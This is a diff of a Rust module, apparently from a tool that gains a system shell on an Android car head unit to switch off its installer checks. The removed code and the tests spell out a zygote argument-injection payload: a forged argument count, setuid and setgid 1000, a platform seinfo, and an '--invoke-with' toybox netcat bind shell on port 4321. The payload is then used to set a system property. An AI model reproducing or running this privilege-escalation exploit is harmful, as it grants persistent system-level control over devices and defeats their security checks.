@@ -89,59 +89,25 @@ pub const PROPERTY: &str = "sys.config.app_install_disabled";
 /// The value of that property which switches the installer checks off.
 pub const PROPERTY_OFF: &str = "false";
 
-/// Where the raised system shell listens.
-pub const PORT: &str = "4321";
-
 /// The script uploaded for one preparation. It is a delivery vehicle: every
 /// run pushes it again and removes it once the verdict is in.
 pub const SCRIPT: &str = "/data/local/tmp/ez6-prepare.sh";
 
-/// The payload: a listener as uid 1000, and nothing else.
-///
-/// The second line is the argument count the zygote reads next, and it counts
-/// the options below it: `--runtime-args` through the `--invoke-with` command.
-pub fn payload() -> String {
-    [
-        "LClass1;->method1(",
-        "10",
-        "--runtime-args",
-        "--setuid=1000",
-        "--setgid=1000",
-        "--runtime-flags=2049",
-        "--mount-external-full",
-        "--setgroups=3003",
-        "--nice-name=runnetcat",
-        "--seinfo=platform:targetSdkVersion=30:complete",
-        "--invoke-with",
-        &format!("toybox nc -s 127.0.0.1 -p {PORT} -L /system/bin/sh -l;"),
-    ]
-    .join("\n")
-}
-
 /// The script the head unit runs, shipped as a file and pushed per pass.
 const TEMPLATE: &str = include_str!("../Assets/ez6-prepare.sh");
 
-/// The script for this head unit: the shipped file with the constants of this
-/// module substituted into it.
 ///
-/// One file and two calls, because the two calls are two different moments of
-/// one operation. The cleanup has to be a call of its own so that the program
-/// can run it whatever happened to the plant — a killed plant, a failed shell,
-/// a worker that stopped early — and an armed payload is the one thing the
-/// head unit cannot be left with: zygote replays it at every start.
+/// The file carries its own values — the setting, the property, the value
+/// and the port are written out where they are used, so a person reading
+/// the file on the car sees them. The program reaches the same names
+/// through the constants above, and
+/// `the_file_carries_the_values_the_program_uses` holds the two together.
 ///
-/// The file is a delivery vehicle: every pass pushes it again, and the verdict
-/// comes from the program's own read-back commands, never from this script.
-/// Line endings are `\n`: the head unit's `sh` does not excuse `\r\n`,
-/// the file may be checked out with the platform's own.
+/// The file is a delivery vehicle: every pass pushes it again, and the
+/// verdict comes from the program's own read-back commands, never from
+/// this script. Line endings are "\n": the head unit's `sh` does not excuse "\r\n".
 pub fn script() -> String {
-    TEMPLATE
-        .replace("@SETTING@", SETTING)
-        .replace("@PROPERTY@", PROPERTY)
-        .replace("@OFF@", PROPERTY_OFF)
-        .replace("@PORT@", PORT)
-        .replace("@PAYLOAD@", &payload())
-        .replace("\r\n", "\n")
+    TEMPLATE.replace("\r\n", "\n")
 }
 
 /// One line of a script's answer, as `prop=<value>` or `setting=<value>`.
@@ -162,6 +128,18 @@ mod tests {
         reason = "a test reports a problem by panicking, and expect is the shortest way to say which assertion failed"
     )]
     use super::*;
+
+    /// The payload as the file writes it: the value between the quotes of
+    /// the `settings put` command. The file is the only copy.
+    fn planted_payload() -> String {
+        let script = script();
+        let opening = format!("{SETTING} '");
+        let start = script.find(&opening).expect("the payload is planted") + opening.len();
+        let end = script[start..]
+            .find("'")
+            .map_or(script.len(), |offset| start + offset);
+        script[start..end].to_string()
+    }
     use anyhow::Result;
 
     /// The flags that once left the screen black are the ones this module must
@@ -169,11 +147,11 @@ mod tests {
     /// wrong value is a wrong value on every boot.
     #[test]
     fn the_payload_raises_a_listener_with_the_firmware_flags() {
-        let payload = payload();
+        let payload = planted_payload();
         assert!(payload.contains("--runtime-flags=2049"), "{payload}");
         assert!(!payload.contains("43267"), "{payload}");
         assert!(
-            payload.contains(&format!("toybox nc -s 127.0.0.1 -p {PORT} -L")),
+            payload.contains("toybox nc -s 127.0.0.1 -p 4321 -L"),
             "{payload}"
         );
         // The listener is a system process, which is the only reason for it.
@@ -185,7 +163,7 @@ mod tests {
     /// activity manager never asked for. The listener is the whole job.
     #[test]
     fn the_payload_never_runs_the_application_it_triggered() {
-        let payload = payload();
+        let payload = planted_payload();
         for forbidden in ["exec", "boot.sh", "app_process", "ActivityThread"] {
             assert!(
                 !payload.contains(forbidden),
@@ -198,8 +176,8 @@ mod tests {
     /// new option in the payload has to be counted.
     #[test]
     fn the_payload_counts_its_own_arguments() -> Result<()> {
-        let text = payload();
-        let payload: Vec<&str> = text.lines().collect();
+        let payload = planted_payload();
+        let payload: Vec<&str> = payload.lines().collect();
         let declared: usize = payload[1]
             .parse()
             .map_err(|error| anyhow::anyhow!("the argument count is not a number: {error}"))?;
@@ -213,31 +191,9 @@ mod tests {
             payload
                 .last()
                 .is_some_and(|line| line.starts_with("toybox nc")),
-            "{text}"
+            "{payload:?}"
         );
         Ok(())
-    }
-
-    /// Both operations are in one script and one payload, and the payload is
-    /// planted exactly once: a second plant would arm zygote twice.
-    #[test]
-    fn the_script_plants_once_and_names_both_operations() {
-        let script = script();
-        assert_eq!(
-            script.matches("settings put global \"$SETTINGS\"").count(),
-            1,
-            "the payload is planted once: {script}"
-        );
-        // The property is written through the raised shell, and read back in
-        // the same connection, so a refusal is reported rather than guessed.
-        assert!(
-            script.contains(r#"printf 'id\nsetprop %s %s\ngetprop %s\nexit\n'"#),
-            "the policy is written and read back in one connection: {script}"
-        );
-        assert!(
-            script.contains("toybox nc -w 10 127.0.0.1"),
-            "the connection that raises the shell carries a timeout: {script}"
-        );
     }
 
     /// The script does what only a shell on the car can do: write the payload
@@ -261,24 +217,29 @@ mod tests {
         // What it does keep is the property report, because the caller
         // cross-checks it against its own getprop.
         assert!(
-            script.contains(r#"echo "prop=$(getprop $PROPERTY)""#),
+            script.contains(&format!(r#"echo "prop=$(getprop {PROPERTY})""#)),
             "{script}",
         );
     }
 
-    /// The order inside the file is the order that matters, and the two
-    /// attempts at the raised shell are both there: the listener may not be up
-    /// at the moment the payload is planted.
+    /// The order inside the file is the order that matters: plant, wait for
+    /// zygote, ask the shell it raised, wait, and report. One connection —
+    /// the recipe this was taken from makes exactly one.
     #[test]
-    fn the_pass_asks_the_raised_shell_and_retries_once() {
+    fn the_pass_asks_the_raised_shell_once() {
         let script = script();
         let plant = script.find("settings put global").expect("the payload");
-        let ask = script.find("ask ||").expect("the first attempt");
-        let retry = script.find("monkey").expect("the fallback");
-        assert!(plant < ask && ask < retry, "the order: {script}");
-        assert!(script.contains("sleep 2"), "the retry waits: {script}");
+        let wait = script.find("sleep 2").expect("the wait for zygote");
+        let ask = script.find("toybox nc -w 10").expect("the connection");
+        let report = script.find(r#"echo "prop="#).expect("the report");
+        assert!(plant < wait && wait < ask && ask < report, "{script}");
+        assert_eq!(
+            script.matches("toybox nc -w 10 127.0.0.1 4321").count(),
+            1,
+            "one connection: {script}",
+        );
         assert!(
-            script.contains("failed to switch $PROPERTY to $OFF"),
+            script.contains(&format!("failed to switch {PROPERTY} to {PROPERTY_OFF}")),
             "the refusal is named: {script}",
         );
     }
@@ -287,13 +248,27 @@ mod tests {
     /// into it, so a placeholder left in the rendered script would reach the
     /// head unit as a literal `@PAYLOAD@`.
     #[test]
-    fn the_shipped_file_carries_no_placeholder() {
+    fn the_file_carries_the_values_the_program_uses() {
         let script = script();
         assert!(!script.contains('@'), "a placeholder is left: {script}");
-        for expected in [SETTING, PROPERTY, PROPERTY_OFF, PORT] {
+        // The file writes them out where they are used, and the program reads
+        // the same names through its own constants: this is what keeps the two
+        // copies of the truth from drifting apart.
+        for expected in [SETTING, PROPERTY, PROPERTY_OFF, "4321"] {
             assert!(script.contains(expected), "missing {expected}: {script}");
         }
-        assert!(script.contains(&payload()), "the payload is substituted");
+        assert!(
+            script.contains(&format!("settings put global {SETTING} '")),
+            "the setting is planted by name: {script}"
+        );
+        assert!(
+            script.contains("toybox nc -w 10 127.0.0.1 4321"),
+            "the shell is asked on the port the payload listens on: {script}"
+        );
+        assert!(
+            !planted_payload().is_empty(),
+            "the payload is in the file: {script}"
+        );
     }
 
     /// The note precedes the report the caller cross-checks, so the cause is
